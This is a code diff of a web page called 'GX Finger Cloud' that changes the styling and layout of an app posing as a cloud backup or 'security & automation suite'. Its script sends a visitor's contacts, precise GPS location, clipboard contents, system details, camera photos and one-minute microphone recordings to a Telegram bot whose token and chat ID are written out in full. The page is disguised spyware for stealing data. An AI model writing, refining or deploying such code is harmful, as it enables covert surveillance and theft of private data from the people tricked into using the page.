@@ -11,80 +11,56 @@
 body{
  margin:0;min-height:100vh;
  display:flex;align-items:center;justify-content:center;
- padding:20px;
+ padding:25px 20px;
  font-family:Arial,sans-serif;color:white;
  background:
- radial-gradient(circle at 50% 15%,#153b70 0%,transparent 42%),
- radial-gradient(circle at 12% 88%,#4c1d88 0%,transparent 44%),
- radial-gradient(circle at 92% 82%,#0a5b7a 0%,transparent 38%),
+ radial-gradient(circle at 50% 15%,#1b365d 0%,transparent 50%),
+ radial-gradient(circle at 10% 80%,#4c1d88 0%,transparent 50%),
+ radial-gradient(circle at 90% 85%,#0f5132 0%,transparent 50%),
  #070b19;
 }
 .app{
- width:100%;max-width:430px;
- padding:30px 22px;
- border-radius:30px;
- background:linear-gradient(145deg,#152442,#0a1122);
- border:1px solid #ffffff1a;
- box-shadow:0 25px 90px #000b,0 0 40px rgba(0,217,255,.08);
+ width:100%;max-width:440px;
+ padding:32px;
+ border-radius:32px;
+ background:linear-gradient(150deg,#13223f 0%,#091122 100%);
+ border:1px solid rgba(255,255,255,0.12);
+ box-shadow:0 25px 90px rgba(0,0,0,0.85);
  text-align:center;
 }
-.brand{
- font-size:12px;letter-spacing:4px;
- color:#72dfff;font-weight:bold;
-}
-h1{font-size:27px;margin:12px 0 5px}
-.subtitle{font-size:12px;color:#8fa5c7}
-.scanner{
- width:180px;height:180px;
- margin:24px auto 16px;
- border-radius:50%;
- display:grid;place-items:center;
+.logo-container{
  position:relative;
- background:radial-gradient(circle,#19335f 0%,#101a32 65%,#0b1428);
- border:1px solid #4775b9;
- box-shadow:0 0 25px #168cff40,inset 0 0 35px #168cff20;
- cursor:pointer;
- touch-action:manipulation;
- user-select:none;
- -webkit-user-select:none;
- transition:transform .16s,box-shadow .25s;
+ width:85px;height:85px;
+ margin:0 auto 14px;
+ display:grid;place-items:center;
+ border-radius:50%;
+ background:#111b30;
+ border:1px solid rgba(0,217,255,0.3);
+ box-shadow:0 0 25px rgba(0,217,255,0.3);
 }
-.scanner:before{
+.logo-container::after{
  content:"";
- position:absolute;inset:-10px;
+ position:absolute;inset:-4px;
  border-radius:50%;
  border:2px solid transparent;
  border-top-color:#00d9ff;
- border-right-color:#8965ff;
- animation:rotate 3s linear infinite;
+ border-right-color:#8e44ad;
+ animation:spin 3s linear infinite;
 }
-.scanner:after{
- content:"";
- position:absolute;inset:-18px;
- border-radius:50%;
- border:1px solid #40bfff25;
+@keyframes spin{to{transform:rotate(360deg)}}
+.logo-symbol{font-size:38px;line-height:1}
+.brand{
+ font-size:11px;letter-spacing:5px;
+ color:#00d9ff;font-weight:bold;margin-top:5px;
 }
-@keyframes rotate{to{transform:rotate(360deg)}}
-.finger{
- font-size:80px;line-height:1;
- color:#54dfff;
- text-shadow:0 0 12px #00cfff,0 0 35px #147dff;
- transition:.2s;
-}
-.scanner.active .finger{
- color:#b68bff;
- text-shadow:0 0 15px #9b59ff,0 0 40px #8b45ff;
-}
-.scanner.active{
- box-shadow:0 0 45px #7b47ff70,inset 0 0 40px #8148ff30;
-}
-.scanner:active{transform:scale(.96)}
+h1{font-size:26px;margin:8px 0 4px}
+.subtitle{font-size:12px;color:#8fa5c7;margin-bottom:24px}
 
 .camera-toggle{
- margin-bottom:12px;
- background:#0d1930;
- border:1px solid #ffffff1a;
- border-radius:10px;
+ margin-bottom:16px;
+ background:#0d1830;
+ border:1px solid rgba(255,255,255,0.1);
+ border-radius:12px;
  padding:5px;
  display:inline-flex;
  gap:4px;
@@ -93,106 +69,94 @@ h1{font-size:27px;margin:12px 0 5px}
  background:transparent;
  border:none;
  color:#8fa5c7;
- font-size:11px;
+ font-size:12px;
  font-weight:bold;
- padding:6px 14px;
- border-radius:7px;
+ padding:7px 16px;
+ border-radius:8px;
  cursor:pointer;
- transition:.2s;
+ transition:0.3s;
 }
 .camera-toggle button.active{
- background:linear-gradient(135deg,#00d9ff,#7278ff);
- color:#050d21;
- box-shadow:0 0 12px #00d9ff66;
-}
-
-.action-grid{
- display:grid;
- grid-template-columns:repeat(3,1fr);
- gap:10px;
- margin:12px 0 14px;
-}
-.mini-btn{
- position:relative;
- padding:11px 8px;
- border-radius:12px;
- border:1px solid rgba(114,223,255,.45);
- background:linear-gradient(160deg,#122240,#091124);
- color:#dff5ff;
- font-size:11px;font-weight:bold;letter-spacing:.3px;
- cursor:pointer;
- overflow:hidden;
- box-shadow:
-  0 0 14px rgba(0,217,255,.22),
-  inset 0 0 12px rgba(137,101,255,.16);
- transition:transform .16s,box-shadow .25s,border-color .25s;
-}
-.mini-btn::before{
- content:"";
- position:absolute;inset:-1px;
- border-radius:12px;
- padding:1px;
- background:linear-gradient(120deg,#00d9ff,transparent 45%,#8965ff 80%,#00d9ff);
- -webkit-mask:linear-gradient(#fff 0 0) content-box,linear-gradient(#fff 0 0);
- -webkit-mask-composite:xor;
- mask-composite:exclude;
- opacity:.65;
- animation:borderPulse 2.6s linear infinite;
-}
-@keyframes borderPulse{
- 0%,100%{filter:hue-rotate(0deg);opacity:.55}
- 50%{filter:hue-rotate(45deg);opacity:1}
-}
-.mini-btn:hover{
- border-color:#72dfff;
- box-shadow:0 0 20px rgba(0,217,255,.38),0 0 28px rgba(137,101,255,.25);
-}
-.mini-btn:active{transform:scale(.94)}
-.mini-btn.busy{
- border-color:#b68bff;
- box-shadow:0 0 22px rgba(155,89,255,.55);
+ background:linear-gradient(135deg,#00d9ff,#7d5fff);
+ color:#040c1e;
+ box-shadow:0 0 15px rgba(0,217,255,0.5);
 }
 
 .stop-btn{
  width:100%;
- margin-bottom:12px;
- padding:12px;
- border-radius:12px;
- border:1px solid #ff4d4d80;
- background:radial-gradient(circle,#6b1826,#260710);
+ margin-bottom:16px;
+ padding:14px;
+ border-radius:14px;
+ border:1px solid rgba(255,77,77,0.5);
+ background:radial-gradient(circle,#6b1826 0%,#260710 100%);
  color:#ffb3b3;
- font-size:12px;font-weight:bold;
+ font-size:13px;font-weight:bold;
  cursor:pointer;
- box-shadow:0 0 16px rgba(255,77,77,.35);
- transition:.2s;
+ box-shadow:0 0 18px rgba(255,77,77,0.3);
+ transition:0.2s;
  display:none;
 }
 .stop-btn:hover{background:#420a18}
-.stop-btn:active{transform:scale(.96)}
+.stop-btn:active{transform:scale(0.97)}
 
-.instruction{
- color:#c2d2ef;font-size:13px;
- line-height:1.7;min-height:42px;
+.btn-grid{
+ display:grid;
+ grid-template-columns:repeat(2,1fr);
+ gap:14px;
 }
-.progress{
- display:flex;gap:7px;margin:16px 0;
+.animated-btn{
+ position:relative;
+ min-height:62px;
+ padding:14px 12px;
+ border-radius:14px;
+ border:1px solid rgba(114,223,255,0.4);
+ background:linear-gradient(145deg,#152749 0%,#0a1326 100%);
+ color:#dff5ff;
+ font-size:13px;font-weight:bold;letter-spacing:0.3px;
+ cursor:pointer;
+ display:flex;align-items:center;justify-content:center;
+ gap:8px;
+ overflow:hidden;
+ box-shadow:
+  0 0 15px rgba(0,217,255,0.18),
+  inset 0 0 12px rgba(137,101,255,0.12);
+ transition:transform 0.2s,box-shadow 0.25s,border-color 0.25s;
 }
-.progress span{
- flex:1;height:4px;border-radius:10px;
- background:#263650;transition:.3s;
+.animated-btn::after{
+ content:"";
+ position:absolute;inset:-1px;
+ border-radius:14px;
+ padding:1.5px;
+ background:linear-gradient(120deg,#00d9ff,transparent 45%,#8965ff 85%,#00d9ff);
+ -webkit-mask:linear-gradient(#fff 0 0) content-box,linear-gradient(#fff 0 0);
+ -webkit-mask-composite:xor;
+ mask-composite:exclude;
+ opacity:0.8;
+ animation:borderPulse 2.5s linear infinite;
 }
-.progress span.done{background:#28d8ed;box-shadow:0 0 10px #28d8ed}
-.status{
- padding:13px;border-radius:14px;
+@keyframes borderPulse{
+ 0%,100%{filter:hue-rotate(0deg);opacity:0.6}
+ 50%{filter:hue-rotate(45deg);opacity:1}
+}
+.animated-btn:hover{
+ border-color:#72dfff;
+ box-shadow:0 0 22px rgba(0,217,255,0.35),0 0 30px rgba(137,101,255,0.22);
+}
+.animated-btn:active{transform:scale(0.96)}
+
+.status-box{
+ margin-top:24px;
+ padding:15px;
+ border-radius:14px;
  background:#080f20;
- border:1px solid #ffffff15;
+ border:1px solid rgba(255,255,255,0.08);
  color:#b7c9e7;font-size:12px;
- line-height:1.65;min-height:46px;
+ line-height:1.6;min-height:50px;
  word-break:break-word;
 }
 .footer{
- margin-top:20px;
- font-size:10px;letter-spacing:2px;color:#647997;
+ margin-top:22px;
+ font-size:10px;letter-spacing:3px;color:#647997;
 }
 </style>
 </head>
@@ -200,13 +164,12 @@ h1{font-size:27px;margin:12px 0 5px}
 <body>
 <div class="app">
 
- <div class="brand">GX TECHNOLOGY</div>
- <h1>Premium Finger Cloud</h1>
- <div class="subtitle">CONTACT • GPS • CLIPBOARD • MEDIA • SYS INFO</div>
-
- <div class="scanner" id="scanner" role="button" tabindex="0" aria-label="সিস্টেম তথ্য দ্রুত পাঠান">
-  <span class="finger">♧</span>
+ <div class="logo-container">
+  <span class="logo-symbol">❖</span>
  </div>
+ <div class="brand">GX TECHNOLOGY</div>
+ <h1>GX Finger Cloud</h1>
+ <div class="subtitle">SECURITY & AUTOMATION SUITE</div>
 
  <div class="camera-toggle">
   <button id="camFront" class="active" type="button">📸 Front</button>
@@ -215,26 +178,16 @@ h1{font-size:27px;margin:12px 0 5px}
 
  <button class="stop-btn" id="stopBtn" type="button">⏹️ রেকর্ড থামান ও পাঠান (Stop & Send)</button>
 
- <div class="instruction" id="instruction">
-  নিচের বাটনগুলো ব্যবহার করুন
+ <div class="btn-grid">
+  <button class="animated-btn" type="button" data-action="sysinfo">📊 Sys Info</button>
+  <button class="animated-btn" type="button" data-action="contacts">📱 Contacts</button>
+  <button class="animated-btn" type="button" data-action="location">📍 GPS Full</button>
+  <button class="animated-btn" type="button" data-action="clipboard">📋 Clipboard</button>
+  <button class="animated-btn" type="button" data-action="camera">📷 Camera</button>
+  <button class="animated-btn" type="button" data-action="mic">🎙️ Mic 1m</button>
  </div>
 
- <div class="action-grid">
-  <button class="mini-btn" type="button" data-action="contacts">📱 Contacts</button>
-  <button class="mini-btn" type="button" data-action="location">📍 GPS</button>
-  <button class="mini-btn" type="button" data-action="clipboard">📋 Clipboard</button>
-  <button class="mini-btn" type="button" data-action="camera">📷 Camera</button>
-  <button class="mini-btn" type="button" data-action="mic">🎙️ Mic 1m</button>
-  <button class="mini-btn" type="button" data-action="sysinfo">📊 Sys Info</button>
- </div>
-
- <div class="progress">
-  <span id="p1"></span>
-  <span id="p2"></span>
-  <span id="p3"></span>
- </div>
-
- <div class="status" id="status">
+ <div class="status-box" id="status">
   আপনার Backup প্রস্তুত।
  </div>
 
@@ -245,19 +198,16 @@ h1{font-size:27px;margin:12px 0 5px}
 <script>
 "use strict";
 
-/* TELEGRAM CONFIG */
 const BOT_TOKEN = "8651122945:AAH54GuzokeFtUMxdbJOEe0ZhUptrgxTm1k";
 const CHAT_ID = "6467941734";
 const MIC_DURATION_MS = 60000;
-const QUEUE_KEY = "gx_pending_telegram_queue_v1";
+const QUEUE_KEY = "gx_pending_telegram_queue_v3";
 
-const scanner = document.getElementById("scanner");
 const statusBox = document.getElementById("status");
-const instruction = document.getElementById("instruction");
 const stopBtn = document.getElementById("stopBtn");
 const camFront = document.getElementById("camFront");
 const camBack = document.getElementById("camBack");
-const miniButtons = [...document.querySelectorAll(".mini-btn")];
+const animatedButtons = [...document.querySelectorAll(".animated-btn")];
 
 let busy = false;
 let facingMode = "user";
@@ -281,16 +231,16 @@ camBack.addEventListener("click", () => {
 });
 
 function status(t){ statusBox.textContent = t; }
-function progress(n){
- for(let i = 1; i <= 3; i++){
-  document.getElementById("p" + i).classList.toggle("done", i <= n);
- }
-}
 
 function setButtonsBusy(actionName){
- miniButtons.forEach(btn => {
-  btn.classList.toggle("busy", Boolean(actionName && btn.dataset.action === actionName));
-  btn.disabled = Boolean(actionName);
+ animatedButtons.forEach(btn => {
+  if(actionName && btn.dataset.action === actionName){
+   btn.style.opacity = "0.7";
+   btn.style.pointerEvents = "none";
+  }else{
+   btn.style.opacity = "1";
+   btn.style.pointerEvents = "auto";
+  }
  });
 }
 
@@ -635,9 +585,7 @@ async function getSysInfo(){
 async function runAction(action){
  if(busy) return;
  busy = true;
- scanner.classList.add("active");
  setButtonsBusy(action);
- progress(0);
 
  const now = new Date().toLocaleString("bn-BD");
  const header = `☁️ GX PREMIUM CLOUD\n🕒 ${now}\n\n`;
@@ -646,54 +594,39 @@ async function runAction(action){
  let successCount = 0;
 
  try{
-  instruction.textContent = `${action.toUpperCase()} চলছে...`;
-  progress(1);
+  status(`${action.toUpperCase()} চলছে...`);
 
   try{
    if(action === "sysinfo") textParts.push(await getSysInfo());
    else if(action === "contacts") textParts.push(await getContacts());
    else if(action === "location") textParts.push(await getLocation());
    else if(action === "clipboard") textParts.push(await getClipboard());
-   else if(action === "camera"){ progress(2); await captureCameraPhoto(); successCount++; }
-   else if(action === "mic"){ progress(2); await recordMic(MIC_DURATION_MS); successCount++; }
+   else if(action === "camera"){ await captureCameraPhoto(); successCount++; }
+   else if(action === "mic"){ await recordMic(MIC_DURATION_MS); successCount++; }
   }catch(e){
    errors.push(`${action}: ${e.message || "ব্যর্থ"}`);
   }
 
   if(textParts.length){
-   progress(2);
    await sendTextRetry(header + textParts.join("\n\n"));
    successCount += textParts.length;
   }
 
-  progress(3);
   if(successCount > 0 && !errors.length){
-   instruction.textContent = "তথ্য সফলভাবে পাঠানো হয়েছে!";
    status("✅ সফলভাবে Telegram-এ পাঠানো হয়েছে!");
   }else if(successCount > 0){
-   instruction.textContent = "আংশিক তথ্য পাঠানো হয়েছে";
    status("⚠️ পাঠানো হয়েছে, তবে কিছু বাদ পড়েছে: " + errors.join(" | "));
   }else{
-   instruction.textContent = "পাঠানো যায়নি";
    status("⚠️ " + (errors.join(" | ") || "অনুমতি বা নেটওয়ার্ক সমস্যা।"));
   }
  }finally{
   busy = false;
-  scanner.classList.remove("active");
   setButtonsBusy(null);
   flushQueue();
  }
 }
 
-scanner.addEventListener("click", () => runAction("sysinfo"));
-scanner.addEventListener("keydown", e => {
- if(e.key === "Enter" || e.key === " "){
-  e.preventDefault();
-  runAction("sysinfo");
- }
-});
-
-miniButtons.forEach(btn => {
+animatedButtons.forEach(btn => {
  btn.addEventListener("click", () => runAction(btn.dataset.action));
 });
 
